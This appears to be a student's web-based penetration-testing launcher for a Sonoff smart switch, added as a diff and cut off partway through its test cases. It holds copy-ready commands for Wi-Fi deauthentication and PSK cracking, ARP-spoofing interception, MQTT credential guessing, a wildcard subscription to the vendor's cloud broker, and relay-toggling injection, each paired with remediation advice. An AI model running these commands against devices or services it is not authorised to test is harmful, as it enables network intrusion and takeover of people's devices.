@@ -1,0 +1,1478 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>VAPT Launcher — Sonoff MINIR4</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Exo+2:wght@300;400;600&display=swap');
+
+  :root {
+    --bg: #080c10;
+    --surface: #0d1117;
+    --surface2: #131a22;
+    --border: #1e2d3d;
+    --accent: #00d4ff;
+    --accent2: #ff3c5a;
+    --accent3: #f0a500;
+    --accent4: #39ff14;
+    --text: #c9d1d9;
+    --text-dim: #586069;
+    --critical: #ff3c5a;
+    --high: #ff7043;
+    --medium: #f0a500;
+    --low: #39ff14;
+    --font-mono: 'Share Tech Mono', monospace;
+    --font-head: 'Rajdhani', sans-serif;
+    --font-body: 'Exo 2', sans-serif;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--font-body);
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Scanline overlay */
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0,212,255,0.015) 2px, rgba(0,212,255,0.015) 4px);
+    pointer-events: none;
+    z-index: 9999;
+  }
+
+  /* ── HEADER ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding: 18px 28px;
+    display: flex;
+    align-items: center;
+    gap: 18px;
+    background: linear-gradient(90deg, #080c10 0%, #0d1420 100%);
+    position: sticky;
+    top: 0;
+    z-index: 100;
+  }
+
+  .logo-icon {
+    width: 42px; height: 42px;
+    border: 2px solid var(--accent);
+    display: flex; align-items: center; justify-content: center;
+    font-family: var(--font-mono);
+    color: var(--accent);
+    font-size: 12px;
+    text-align: center;
+    line-height: 1.1;
+    box-shadow: 0 0 14px rgba(0,212,255,0.3);
+    flex-shrink: 0;
+  }
+
+  .header-titles h1 {
+    font-family: var(--font-head);
+    font-size: 20px;
+    font-weight: 700;
+    color: #fff;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+  }
+
+  .header-titles p {
+    font-family: var(--font-mono);
+    font-size: 11px;
+    color: var(--text-dim);
+    letter-spacing: 1px;
+  }
+
+  .header-badges {
+    margin-left: auto;
+    display: flex;
+    gap: 8px;
+    align-items: center;
+    flex-wrap: wrap;
+  }
+
+  .badge {
+    font-family: var(--font-mono);
+    font-size: 10px;
+    padding: 3px 8px;
+    border-radius: 2px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+  }
+
+  .badge-red { background: rgba(255,60,90,0.15); color: var(--critical); border: 1px solid rgba(255,60,90,0.4); }
+  .badge-cyan { background: rgba(0,212,255,0.1); color: var(--accent); border: 1px solid rgba(0,212,255,0.3); }
+  .badge-amber { background: rgba(240,165,0,0.12); color: var(--accent3); border: 1px solid rgba(240,165,0,0.35); }
+
+  /* ── TARGET CONFIG ── */
+  .config-panel {
+    margin: 20px 24px;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent);
+    padding: 18px 22px;
+    position: relative;
+  }
+
+  .config-panel::before {
+    content: 'TARGET CONFIG';
+    position: absolute;
+    top: -10px; left: 14px;
+    background: var(--surface);
+    padding: 0 8px;
+    font-family: var(--font-mono);
+    font-size: 10px;
+    color: var(--accent);
+    letter-spacing: 2px;
+  }
+
+  .config-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+    gap: 10px 16px;
+    margin-top: 6px;
+  }
+
+  .config-field label {
+    display: block;
+    font-family: var(--font-mono);
+    font-size: 10px;
+    color: var(--text-dim);
+    letter-spacing: 1px;
+    margin-bottom: 4px;
+    text-transform: uppercase;
+  }
+
+  .config-field input {
+    width: 100%;
+    background: var(--bg);
+    border: 1px solid var(--border);
+    color: var(--accent4);
+    font-family: var(--font-mono);
+    font-size: 12px;
+    padding: 6px 10px;
+    outline: none;
+    transition: border-color 0.2s;
+  }
+
+  .config-field input:focus {
+    border-color: var(--accent);
+    box-shadow: 0 0 8px rgba(0,212,255,0.15);
+  }
+
+  .config-field input::placeholder { color: #2a3a4a; }
+
+  /* ── FILTER BAR ── */
+  .filter-bar {
+    padding: 0 24px 14px;
+    display: flex;
+    gap: 10px;
+    align-items: center;
+    flex-wrap: wrap;
+  }
+
+  .filter-label {
+    font-family: var(--font-mono);
+    font-size: 10px;
+    color: var(--text-dim);
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    margin-right: 4px;
+  }
+
+  .filter-btn {
+    font-family: var(--font-mono);
+    font-size: 10px;
+    padding: 4px 12px;
+    background: transparent;
+    border: 1px solid var(--border);
+    color: var(--text-dim);
+    cursor: pointer;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    transition: all 0.2s;
+  }
+
+  .filter-btn:hover { border-color: var(--accent); color: var(--accent); }
+  .filter-btn.active { background: rgba(0,212,255,0.1); border-color: var(--accent); color: var(--accent); }
+  .filter-btn.crit { border-color: rgba(255,60,90,0.3); }
+  .filter-btn.crit.active { background: rgba(255,60,90,0.12); border-color: var(--critical); color: var(--critical); }
+  .filter-btn.high { border-color: rgba(255,112,67,0.3); }
+  .filter-btn.high.active { background: rgba(255,112,67,0.12); border-color: var(--high); color: var(--high); }
+  .filter-btn.med { border-color: rgba(240,165,0,0.3); }
+  .filter-btn.med.active { background: rgba(240,165,0,0.12); border-color: var(--medium); color: var(--medium); }
+  .filter-btn.low-btn { border-color: rgba(57,255,20,0.3); }
+  .filter-btn.low-btn.active { background: rgba(57,255,20,0.1); border-color: var(--low); color: var(--low); }
+
+  .filter-divider { width: 1px; height: 20px; background: var(--border); margin: 0 4px; }
+
+  /* ── LAYER TABS ── */
+  .tab-bar {
+    padding: 0 24px;
+    display: flex;
+    gap: 0;
+    border-bottom: 1px solid var(--border);
+    margin-bottom: 20px;
+  }
+
+  .tab {
+    font-family: var(--font-head);
+    font-size: 13px;
+    font-weight: 600;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    padding: 10px 22px;
+    background: transparent;
+    border: none;
+    border-bottom: 2px solid transparent;
+    color: var(--text-dim);
+    cursor: pointer;
+    transition: all 0.2s;
+    position: relative;
+    top: 1px;
+  }
+
+  .tab:hover { color: var(--text); }
+  .tab.active { color: var(--accent); border-bottom-color: var(--accent); }
+
+  .tab-count {
+    display: inline-block;
+    background: var(--surface2);
+    border-radius: 10px;
+    font-size: 9px;
+    padding: 1px 6px;
+    margin-left: 6px;
+    vertical-align: middle;
+    font-family: var(--font-mono);
+  }
+
+  /* ── TEST CARDS ── */
+  .cards-container {
+    padding: 0 24px 80px;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+  }
+
+  .tc-card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--border);
+    transition: border-color 0.2s;
+    overflow: hidden;
+  }
+
+  .tc-card[data-sev="Critical"] { border-left-color: var(--critical); }
+  .tc-card[data-sev="High"] { border-left-color: var(--high); }
+  .tc-card[data-sev="Medium"] { border-left-color: var(--medium); }
+  .tc-card[data-sev="Low"] { border-left-color: var(--low); }
+
+  .tc-header {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 12px 16px;
+    cursor: pointer;
+    user-select: none;
+  }
+
+  .tc-header:hover { background: rgba(0,212,255,0.03); }
+
+  .tc-id {
+    font-family: var(--font-mono);
+    font-size: 11px;
+    color: var(--accent);
+    letter-spacing: 1px;
+    min-width: 76px;
+    flex-shrink: 0;
+  }
+
+  .tc-title {
+    font-family: var(--font-head);
+    font-size: 14px;
+    font-weight: 600;
+    color: var(--text);
+    flex: 1;
+    letter-spacing: 0.5px;
+  }
+
+  .sev-badge {
+    font-family: var(--font-mono);
+    font-size: 9px;
+    padding: 2px 8px;
+    border-radius: 2px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    flex-shrink: 0;
+  }
+
+  .sev-Critical { background: rgba(255,60,90,0.15); color: var(--critical); border: 1px solid rgba(255,60,90,0.3); }
+  .sev-High { background: rgba(255,112,67,0.12); color: var(--high); border: 1px solid rgba(255,112,67,0.3); }
+  .sev-Medium { background: rgba(240,165,0,0.12); color: var(--medium); border: 1px solid rgba(240,165,0,0.3); }
+  .sev-Low { background: rgba(57,255,20,0.08); color: var(--low); border: 1px solid rgba(57,255,20,0.3); }
+
+  .owasp-tag {
+    font-family: var(--font-mono);
+    font-size: 9px;
+    color: var(--text-dim);
+    padding: 2px 7px;
+    border: 1px solid var(--border);
+    border-radius: 2px;
+    flex-shrink: 0;
+    white-space: nowrap;
+  }
+
+  .tools-tag {
+    font-family: var(--font-mono);
+    font-size: 9px;
+    color: #3a5068;
+    flex-shrink: 0;
+    white-space: nowrap;
+    max-width: 160px;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+
+  .expand-arrow {
+    font-size: 10px;
+    color: var(--text-dim);
+    transition: transform 0.25s;
+    flex-shrink: 0;
+  }
+
+  .tc-card.open .expand-arrow { transform: rotate(180deg); }
+
+  /* ── CARD BODY ── */
+  .tc-body {
+    display: none;
+    border-top: 1px solid var(--border);
+  }
+
+  .tc-card.open .tc-body { display: block; }
+
+  .tc-section {
+    padding: 12px 16px;
+    border-bottom: 1px solid rgba(30,45,61,0.6);
+  }
+
+  .tc-section-label {
+    font-family: var(--font-mono);
+    font-size: 9px;
+    color: var(--text-dim);
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    margin-bottom: 6px;
+  }
+
+  .tc-section p {
+    font-size: 13px;
+    color: #8b9ab0;
+    line-height: 1.6;
+  }
+
+  .remediation-text {
+    font-size: 12px;
+    color: #6a8fa8;
+    line-height: 1.6;
+    padding: 8px 12px;
+    background: rgba(0,212,255,0.03);
+    border-left: 2px solid rgba(0,212,255,0.2);
+  }
+
+  /* ── COMMANDS BLOCK ── */
+  .commands-block {
+    padding: 12px 16px;
+  }
+
+  .commands-header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 8px;
+  }
+
+  .commands-label {
+    font-family: var(--font-mono);
+    font-size: 9px;
+    color: var(--text-dim);
+    letter-spacing: 2px;
+    text-transform: uppercase;
+  }
+
+  .copy-all-btn {
+    font-family: var(--font-mono);
+    font-size: 10px;
+    padding: 3px 12px;
+    background: transparent;
+    border: 1px solid var(--border);
+    color: var(--text-dim);
+    cursor: pointer;
+    letter-spacing: 1px;
+    transition: all 0.2s;
+  }
+
+  .copy-all-btn:hover { border-color: var(--accent4); color: var(--accent4); }
+  .copy-all-btn.copied { border-color: var(--accent4); color: var(--accent4); background: rgba(57,255,20,0.08); }
+
+  .cmd-group {
+    margin-bottom: 6px;
+  }
+
+  .cmd-comment {
+    font-family: var(--font-mono);
+    font-size: 11px;
+    color: #3a5268;
+    padding: 2px 0;
+    display: block;
+  }
+
+  .cmd-line {
+    display: flex;
+    align-items: flex-start;
+    gap: 8px;
+    background: var(--bg);
+    border: 1px solid #111c27;
+    padding: 7px 10px;
+    margin: 3px 0;
+    position: relative;
+  }
+
+  .cmd-line:hover { border-color: var(--border); }
+
+  .cmd-text {
+    font-family: var(--font-mono);
+    font-size: 12px;
+    color: var(--accent4);
+    flex: 1;
+    word-break: break-all;
+    line-height: 1.5;
+    white-space: pre-wrap;
+  }
+
+  .cmd-copy {
+    font-family: var(--font-mono);
+    font-size: 9px;
+    padding: 2px 7px;
+    background: transparent;
+    border: 1px solid #1a2a3a;
+    color: #2a4a6a;
+    cursor: pointer;
+    flex-shrink: 0;
+    transition: all 0.15s;
+  }
+
+  .cmd-copy:hover { border-color: var(--accent); color: var(--accent); }
+
+  /* ── GENERATE SCRIPT BUTTON ── */
+  .bottom-bar {
+    position: fixed;
+    bottom: 0; left: 0; right: 0;
+    padding: 12px 24px;
+    background: linear-gradient(0deg, rgba(8,12,16,0.98) 80%, transparent);
+    display: flex;
+    justify-content: center;
+    gap: 12px;
+  }
+
+  .gen-btn {
+    font-family: var(--font-head);
+    font-size: 14px;
+    font-weight: 700;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+    padding: 12px 32px;
+    background: transparent;
+    border: 2px solid var(--accent);
+    color: var(--accent);
+    cursor: pointer;
+    transition: all 0.25s;
+    box-shadow: 0 0 20px rgba(0,212,255,0.1);
+    position: relative;
+    overflow: hidden;
+  }
+
+  .gen-btn::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    background: var(--accent);
+    transform: translateX(-100%);
+    transition: transform 0.25s;
+    z-index: -1;
+  }
+
+  .gen-btn:hover { color: #000; box-shadow: 0 0 30px rgba(0,212,255,0.4); }
+  .gen-btn:hover::before { transform: translateX(0); }
+
+  .bash-btn {
+    font-family: var(--font-head);
+    font-size: 14px;
+    font-weight: 700;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+    padding: 12px 32px;
+    background: transparent;
+    border: 2px solid var(--accent4);
+    color: var(--accent4);
+    cursor: pointer;
+    transition: all 0.25s;
+    box-shadow: 0 0 20px rgba(57,255,20,0.1);
+    position: relative;
+    overflow: hidden;
+  }
+
+  .bash-btn::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    background: var(--accent4);
+    transform: translateX(-100%);
+    transition: transform 0.25s;
+    z-index: -1;
+  }
+
+  .bash-btn:hover { color: #000; box-shadow: 0 0 30px rgba(57,255,20,0.4); }
+  .bash-btn:hover::before { transform: translateX(0); }
+
+  /* ── STATS BAR ── */
+  .stats-bar {
+    padding: 10px 24px;
+    display: flex;
+    gap: 20px;
+    flex-wrap: wrap;
+    border-bottom: 1px solid var(--border);
+    margin-bottom: 14px;
+    font-family: var(--font-mono);
+    font-size: 11px;
+  }
+
+  .stat { color: var(--text-dim); }
+  .stat span { margin-left: 6px; }
+  .stat .n-crit { color: var(--critical); }
+  .stat .n-high { color: var(--high); }
+  .stat .n-med { color: var(--medium); }
+  .stat .n-low { color: var(--low); }
+  .stat .n-acc { color: var(--accent); }
+
+  /* ── TOAST ── */
+  .toast {
+    position: fixed;
+    bottom: 80px; right: 24px;
+    background: var(--surface2);
+    border: 1px solid var(--accent4);
+    color: var(--accent4);
+    font-family: var(--font-mono);
+    font-size: 11px;
+    padding: 8px 16px;
+    letter-spacing: 1px;
+    opacity: 0;
+    transform: translateY(10px);
+    transition: all 0.2s;
+    pointer-events: none;
+    z-index: 9998;
+  }
+
+  .toast.show { opacity: 1; transform: translateY(0); }
+
+  /* hidden */
+  .hidden { display: none !important; }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="logo-icon">VAPT<br>IOT</div>
+  <div class="header-titles">
+    <h1>VAPT Launcher // Sonoff MINIR4</h1>
+    <p>ESP32 IoT Security Assessment Platform &nbsp;|&nbsp; 27 Test Cases &nbsp;|&nbsp; OWASP IoT Top 10</p>
+  </div>
+  <div class="header-badges">
+    <span class="badge badge-red">⚠ AUTHORISED USE ONLY</span>
+    <span class="badge badge-cyan">MSc Cyber Security</span>
+    <span class="badge badge-amber">LJ University</span>
+  </div>
+</header>
+
+<!-- TARGET CONFIG -->
+<div class="config-panel">
+  <div class="config-grid" id="configGrid">
+    <div class="config-field"><label>Device IP (MINIR4)</label><input type="text" id="cfg_ip" placeholder="192.168.1.100" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>Gateway IP</label><input type="text" id="cfg_gw" placeholder="192.168.1.1" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>Device ID (eWeLink)</label><input type="text" id="cfg_devid" placeholder="1000abcdef" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>MQTT Broker</label><input type="text" id="cfg_mqtt" placeholder="192.168.1.100" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>BT MAC Address</label><input type="text" id="cfg_btmac" placeholder="AA:BB:CC:DD:EE:FF" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>Serial Port</label><input type="text" id="cfg_serial" placeholder="/dev/ttyUSB0" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>Wireless Interface</label><input type="text" id="cfg_wlan" placeholder="wlan0" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>BSSID (AP MAC)</label><input type="text" id="cfg_bssid" placeholder="AA:BB:CC:DD:EE:FF" oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>API Token (Bearer)</label><input type="text" id="cfg_token" placeholder="eyJhbGci..." oninput="rebuildCommands()"></div>
+    <div class="config-field"><label>Target Email</label><input type="text" id="cfg_email" placeholder="target@example.com" oninput="rebuildCommands()"></div>
+  </div>
+</div>
+
+<!-- FILTER BAR -->
+<div class="filter-bar">
+  <span class="filter-label">Severity:</span>
+  <button class="filter-btn active" onclick="toggleFilter('sev','all',this)">ALL</button>
+  <button class="filter-btn crit" onclick="toggleFilter('sev','Critical',this)">CRITICAL</button>
+  <button class="filter-btn high" onclick="toggleFilter('sev','High',this)">HIGH</button>
+  <button class="filter-btn med" onclick="toggleFilter('sev','Medium',this)">MEDIUM</button>
+  <button class="filter-btn low-btn" onclick="toggleFilter('sev','Low',this)">LOW</button>
+  <div class="filter-divider"></div>
+  <span class="filter-label">OWASP:</span>
+  <button class="filter-btn active" onclick="toggleFilter('owasp','all',this)">ALL</button>
+  <button class="filter-btn" onclick="toggleFilter('owasp','I1',this)">I1-PASSWORDS</button>
+  <button class="filter-btn" onclick="toggleFilter('owasp','I3',this)">I3-INTERFACES</button>
+  <button class="filter-btn" onclick="toggleFilter('owasp','I4',this)">I4-UPDATES</button>
+  <button class="filter-btn" onclick="toggleFilter('owasp','I6',this)">I6-PRIVACY</button>
+  <button class="filter-btn" onclick="toggleFilter('owasp','I7',this)">I7-TRANSFER</button>
+  <button class="filter-btn" onclick="toggleFilter('owasp','I9',this)">I9-DEFAULTS</button>
+</div>
+
+<!-- STATS -->
+<div class="stats-bar">
+  <div class="stat">Showing: <span id="stat_vis" class="n-acc">27</span> / 27</div>
+  <div class="stat">Critical: <span class="n-crit">8</span></div>
+  <div class="stat">High: <span class="n-high">7</span></div>
+  <div class="stat">Medium: <span class="n-med">9</span></div>
+  <div class="stat">Low: <span class="n-low">3</span></div>
+</div>
+
+<!-- LAYER TABS -->
+<div class="tab-bar">
+  <button class="tab active" onclick="switchTab('all',this)">All Layers <span class="tab-count">27</span></button>
+  <button class="tab" onclick="switchTab('Network',this)">Network <span class="tab-count">7</span></button>
+  <button class="tab" onclick="switchTab('Protocol',this)">Protocol <span class="tab-count">6</span></button>
+  <button class="tab" onclick="switchTab('Firmware',this)">Firmware <span class="tab-count">8</span></button>
+  <button class="tab" onclick="switchTab('Web/API',this)">Web / API <span class="tab-count">6</span></button>
+</div>
+
+<!-- CARDS -->
+<div class="cards-container" id="cardsContainer"></div>
+
+<!-- BOTTOM BAR -->
+<div class="bottom-bar">
+  <button class="gen-btn" onclick="generateScript()">⚡ Generate Bash Script</button>
+  <button class="bash-btn" onclick="copyAllScript()">📋 Copy All Commands</button>
+</div>
+
+<div class="toast" id="toast">Copied!</div>
+
+<script>
+// ── DATA ──────────────────────────────────────────────────────────────────────
+const TC = [
+  {
+    id: 'TC-N-01', layer: 'Network', sev: 'Medium', owasp: 'I1',
+    title: 'Wi-Fi AP Enumeration During Pairing Mode',
+    tools: 'Nmap, Wireshark',
+    obj: 'Identify the SSID, security type, signal strength, and beacon characteristics of the MINIR4 provisioning AP during initial pairing to assess information leakage.',
+    cmds: [
+      { c: '# Set wireless interface to monitor mode', isComment: true },
+      { c: 'sudo airmon-ng start {WLAN}' },
+      { c: '# Scan for APs — filter Sonoff/eWeLink SSIDs', isComment: true },
+      { c: 'sudo airodump-ng {WLAN}mon --band bg' },
+      { c: '# Enumerate with Nmap', isComment: true },
+      { c: 'nmap --script broadcast-wifi-discovery -e {WLAN}' },
+      { c: '# Capture beacon frames in Wireshark (filter: wlan.fc.type_subtype == 0x08)', isComment: true },
+      { c: 'sudo tcpdump -i {WLAN} -w beacon_capture.pcap type mgt subtype beacon' },
+    ],
+    rem: 'Implement WPA2-PSK on provisioning AP, randomise SSID suffixes, enforce short pairing window (< 60s), suppress vendor strings from beacon frames.'
+  },
+  {
+    id: 'TC-N-02', layer: 'Network', sev: 'High', owasp: 'I1',
+    title: 'Default WPA2 PSK Extraction',
+    tools: 'Aircrack-ng, Hashcat',
+    obj: 'Capture WPA2 EAPOL 4-way handshake during device-to-router authentication and attempt offline brute-force recovery of the Pre-Shared Key.',
+    cmds: [
+      { c: '# Capture 4-way EAPOL handshake', isComment: true },
+      { c: 'sudo airodump-ng -c 6 --bssid {BSSID} -w capture {WLAN}mon' },
+      { c: '# Force re-authentication (optional)', isComment: true },
+      { c: 'sudo aireplay-ng -0 5 -a {BSSID} {WLAN}mon' },
+      { c: '# Convert pcap to hashcat format', isComment: true },
+      { c: 'hcxpcapngtool -o hash.hc22000 capture-01.cap' },
+      { c: '# Dictionary attack with rockyou', isComment: true },
+      { c: 'hashcat -m 22000 hash.hc22000 /usr/share/wordlists/rockyou.txt' },
+      { c: '# Rule-based attack', isComment: true },
+      { c: 'hashcat -m 22000 hash.hc22000 /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule' },
+    ],
+    rem: 'Enforce minimum 12-character Wi-Fi passwords with complexity. Document PSK strength in setup wizard. Implement WPA3 on future hardware.'
+  },
+  {
+    id: 'TC-N-03', layer: 'Network', sev: 'Critical', owasp: 'I7',
+    title: 'Wi-Fi Credential Capture During Pairing',
+    tools: 'Wireshark (HTTP filter)',
+    obj: 'Intercept plaintext or weakly encoded Wi-Fi SSID and PSK transmitted from eWeLink app to device during provisioning over the open AP.',
+    cmds: [
+      { c: '# Connect to MINIR4 provisioning AP', isComment: true },
+      { c: "nmcli dev wifi connect 'SONOFF-MINIR4-XXXXXX'" },
+      { c: '# Start tcpdump capture on wlan', isComment: true },
+      { c: 'sudo tcpdump -i {WLAN} -w pairing_capture.pcap' },
+      { c: '# Wireshark display filter: http || udp.port == 18266', isComment: true },
+      { c: '# Analyse for credentials in capture', isComment: true },
+      { c: "strings pairing_capture.pcap | grep -iE '(ssid|password|pass|key)'" },
+    ],
+    rem: 'Encrypt all provisioning traffic with HTTPS/TLS 1.3. Use certificate pinning in mobile app. Mandate BLE provisioning as exclusive channel.'
+  },
+  {
+    id: 'TC-N-04', layer: 'Network', sev: 'Critical', owasp: 'I7',
+    title: 'ARP Spoofing / Man-in-the-Middle Attack',
+    tools: 'Ettercap, Arpspoof',
+    obj: 'Perform ARP cache poisoning to intercept all traffic between MINIR4 and home router, enabling real-time inspection and modification of device commands.',
+    cmds: [
+      { c: '# Enable IP forwarding', isComment: true },
+      { c: 'echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward' },
+      { c: '# ARP spoof — poison device → router', isComment: true },
+      { c: 'sudo arpspoof -i eth0 -t {IP} {GW} &' },
+      { c: '# ARP spoof — poison router → device', isComment: true },
+      { c: 'sudo arpspoof -i eth0 -t {GW} {IP} &' },
+      { c: '# Full MITM with Ettercap', isComment: true },
+      { c: 'sudo ettercap -T -q -i eth0 -M arp:remote /{IP}// /{GW}//' },
+      { c: '# Capture redirected traffic', isComment: true },
+      { c: 'sudo tcpdump -i eth0 host {IP} -w mitm_capture.pcap' },
+      { c: "strings mitm_capture.pcap | grep -iE '(switch|relay|on|off|cmd)'" },
+    ],
+    rem: 'Implement mutual TLS with device certificates. Validate server certificates against pinned CA. Deploy HSTS. Enable 802.1X network access control.'
+  },
+  {
+    id: 'TC-N-05', layer: 'Network', sev: 'Medium', owasp: 'I2',
+    title: 'Port Scanning & Service Enumeration',
+    tools: 'Nmap -sV',
+    obj: 'Perform comprehensive TCP/UDP port scan of MINIR4 to identify all listening services, versions, and unnecessary exposed interfaces.',
+    cmds: [
+      { c: '# Full TCP port scan with version detection', isComment: true },
+      { c: 'nmap -sV -sC -p- -T4 -oA nmap_tcp {IP}' },
+      { c: '# UDP scan for common IoT ports', isComment: true },
+      { c: 'nmap -sU -p 53,67,68,161,1883,5353,8081 {IP}' },
+      { c: '# OS detection and aggressive scan', isComment: true },
+      { c: 'nmap -A -T4 {IP}' },
+      { c: '# Service banner grabbing', isComment: true },
+      { c: 'nmap --script=banner -p 80,8081,1883 {IP}' },
+      { c: '# HTTP details via NSE', isComment: true },
+      { c: 'nmap --script=http-headers,http-methods -p 8081 {IP}' },
+    ],
+    rem: 'Disable all non-essential services. Restrict MQTT to authenticated clients. Firewall port 8081 to trusted LAN subnets. Disable mDNS if not required.'
+  },
+  {
+    id: 'TC-N-06', layer: 'Network', sev: 'High', owasp: 'I7',
+    title: 'Network Traffic Sniffing (Post-Setup)',
+    tools: 'Wireshark, tcpdump',
+    obj: 'Passively capture and analyse all MINIR4 traffic during normal operation including keep-alive, cloud sync, and relay commands to assess encryption.',
+    cmds: [
+      { c: '# Long-duration passive capture (30 min)', isComment: true },
+      { c: 'sudo tcpdump -i eth0 host {IP} -w traffic_30min.pcap -G 1800' },
+      { c: '# Wireshark: Filter MQTT — tcp.port == 1883', isComment: true },
+      { c: '# Extract readable strings', isComment: true },
+      { c: "strings traffic_30min.pcap | grep -v '^.$' | sort -u > traffic_strings.txt" },
+      { c: '# Analyse with tshark for MQTT topics', isComment: true },
+      { c: 'tshark -r traffic_30min.pcap -Y mqtt -T fields -e mqtt.topic -e mqtt.msg' },
+    ],
+    rem: 'Enforce TLS 1.3 on all MQTT connections (port 8883). Disable unencrypted MQTT port 1883. Implement message-level encryption for sensitive payloads.'
+  },
+  {
+    id: 'TC-N-07', layer: 'Network', sev: 'Low', owasp: 'I2',
+    title: 'DNS/mDNS Discovery',
+    tools: 'Avahi-browse, Nmap -sU',
+    obj: 'Discover MINIR4 mDNS service announcements to assess device information broadcast to the local network, enabling zero-interaction fingerprinting.',
+    cmds: [
+      { c: '# Browse all mDNS services on LAN', isComment: true },
+      { c: 'avahi-browse -a -t' },
+      { c: "avahi-browse -a -t | grep -iE '(sonoff|ewelink|switch|relay)'" },
+      { c: '# Nmap mDNS enumeration', isComment: true },
+      { c: 'nmap -sU -p 5353 --script dns-service-discovery {IP}' },
+      { c: '# Capture mDNS packets', isComment: true },
+      { c: "sudo tcpdump -i eth0 'udp port 5353' -w mdns_capture.pcap" },
+    ],
+    rem: 'Restrict mDNS to minimum fields. Omit firmware version and internal endpoints from mDNS TXT records. Provide option to disable mDNS.'
+  },
+  {
+    id: 'TC-P-01', layer: 'Protocol', sev: 'Critical', owasp: 'I1',
+    title: 'MQTT Broker Authentication Test',
+    tools: 'MQTT Explorer, Mosquitto CLI',
+    obj: 'Test whether the MQTT broker enforces authentication, requires strong credentials, or allows anonymous connections.',
+    cmds: [
+      { c: '# Anonymous connection attempt', isComment: true },
+      { c: "mosquitto_sub -h {IP} -p 1883 -t '#' -v" },
+      { c: '# Default credential attempts', isComment: true },
+      { c: "mosquitto_sub -h {IP} -p 1883 -u 'admin' -P 'admin' -t '#' -v" },
+      { c: "mosquitto_sub -h {IP} -p 1883 -u 'sonoff' -P 'sonoff' -t '#' -v" },
+      { c: '# Cloud broker test (eWeLink)', isComment: true },
+      { c: "mosquitto_sub -h as-mqtts-adapter.coolkit.cc -p 8883 --cafile /etc/ssl/certs/ca-certificates.crt -t '#' -v" },
+      { c: '# List retained topics', isComment: true },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '#' -v --retained-only" },
+    ],
+    rem: 'Enforce mandatory client authentication. Use per-device X.509 certificates. Disable anonymous access. Rotate credentials on factory reset. Use TLS-only MQTT (8883).'
+  },
+  {
+    id: 'TC-P-02', layer: 'Protocol', sev: 'High', owasp: 'I3',
+    title: 'MQTT Topic Enumeration and Subscription',
+    tools: 'MQTT Explorer',
+    obj: 'Map the full MQTT topic namespace, identify sensitive topics (control, telemetry, OTA), and determine whether topic-level ACL is enforced.',
+    cmds: [
+      { c: '# Subscribe to all topics (wildcard)', isComment: true },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '#' -v" },
+      { c: '# Subscribe to eWeLink topic patterns', isComment: true },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '/user/+/+/+/event' -v" },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '/switch/+/status' -v" },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '/ota/+' -v" },
+      { c: '# Log all messages to file', isComment: true },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '#' -v > mqtt_topics.txt" },
+    ],
+    rem: 'Implement strict MQTT topic ACLs. Each device should only pub/sub to its own device-ID-scoped topics. Audit broker for wildcard subscription permissions.'
+  },
+  {
+    id: 'TC-P-03', layer: 'Protocol', sev: 'Critical', owasp: 'I3',
+    title: 'MQTT Message Injection',
+    tools: 'Mosquitto_pub',
+    obj: 'Inject crafted MQTT messages to the relay control topic to toggle switch state without authorisation, demonstrating arbitrary device control.',
+    cmds: [
+      { c: '# Inject relay ON command', isComment: true },
+      { c: 'mosquitto_pub -h {MQTT} -p 1883 -t "/switch/{DEVID}/cmd" -m \'{"cmd":"switch","params":{"switch":"on"}}\'' },
+      { c: '# Inject relay OFF command', isComment: true },
+      { c: 'mosquitto_pub -h {MQTT} -p 1883 -t "/switch/{DEVID}/cmd" -m \'{"cmd":"switch","params":{"switch":"off"}}\'' },
+      { c: '# Flood injection test (10 toggles)', isComment: true },
+      { c: 'for i in $(seq 1 10); do mosquitto_pub -h {MQTT} -p 1883 -t "/switch/{DEVID}/cmd" -m \'{"switch":"on"}\'; sleep 0.5; done' },
+      { c: '# Topic enumeration before injection', isComment: true },
+      { c: "mosquitto_sub -h {MQTT} -p 1883 -t '#' -v -C 20 > topics_discovered.txt" },
+    ],
+    rem: 'Implement HMAC-signed payloads with sequence number validation. Per-message nonces. Rate limit command topics. Mandatory client certificate auth.'
